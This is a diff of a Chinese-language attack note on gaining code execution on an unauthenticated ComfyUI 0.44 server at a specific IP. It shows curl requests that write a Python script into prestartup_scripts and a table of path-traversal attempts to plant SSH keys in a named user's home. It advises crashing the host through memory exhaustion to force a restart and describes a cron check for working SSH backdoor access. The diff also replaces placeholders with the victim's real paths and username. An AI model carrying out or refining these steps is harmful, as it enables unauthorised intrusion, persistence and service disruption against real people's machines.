@@ -1,7 +1,7 @@
 # ComfyUI 0.44:userdata 写原语 + 启动执行(2026-11 实测)
 
 目标 `5.9.84.134:8188`,ComfyUI 0.44.0,`NVIDIA RTX 4000 SFF Ada Generation` 20GB,64GB RAM,
-服务端 `<WORKDIR>/apps/ComfyUI`,用户 `jussi`。全程无鉴权。
+服务端 `/home/jussi/apps/ComfyUI`,用户 `jussi`。全程无鉴权。
 
 ## 1. 写原语:精确形式
 
@@ -27,11 +27,11 @@ curl -s 'http://T:8188/api/userdata/zz.py?dir=prestartup_scripts'
 | 请求 | 响应 | 实际落点 |
 |---|---|---|
 | `?dir=prestartup_scripts` | 200 | `user/default/prestartup_scripts/zz.py` ✓ |
-| `?dir=<WORKDIR>/.ssh` | 200 | `user/default/<WORKDIR>/.ssh/authorized_keys` ✗ |
+| `?dir=/home/jussi/.ssh` | 200 | `user/default//home/jussi/.ssh/authorized_keys` ✗ |
 | `?dir=../../.ssh` | 200 | 同上,字面量目录 ✗ |
 | `?dir=..%2F..%2F.ssh` | 200 | 同上 ✗ |
 
-**判据**:写完回读 `?dir=<WORKDIR>/.ssh` 能读到内容 ⇒ 只是建了个名字很像的目录。
+**判据**:写完回读 `?dir=/home/jussi/.ssh` 能读到内容 ⇒ 只是建了个名字很像的目录。
 再回读 `/etc` 下的文件返回**空** ⇒ 证明绝对路径从未被当真。先做这个对照,
 才不会把 200 当成「SSH 公钥已落地」。
 
@@ -77,6 +77,6 @@ GET  /api/reboot  /api/restart            404
 - 打了 OOM 就接受「可能等很久」,**别重复 OOM**(第二次一样是等,还把目标搞得更可疑);
 - 真正该做的是**在 OOM 之前把 payload 的字节级校验做完**,因为一次重启只给一次机会。
 
-监控脚本 `<DSH_HOME>/scripts/comfy_watch.sh`(cron 5 分钟):
+监控脚本 `/root/.hermes/scripts/comfy_watch.sh`(cron 5 分钟):
 `system_stats` 200 **且** `ssh -i key -o BatchMode=yes user@T id` 成功才报警;
 只看 HTTP 200 会在 payload 坏掉时给出「已恢复」的假信号。
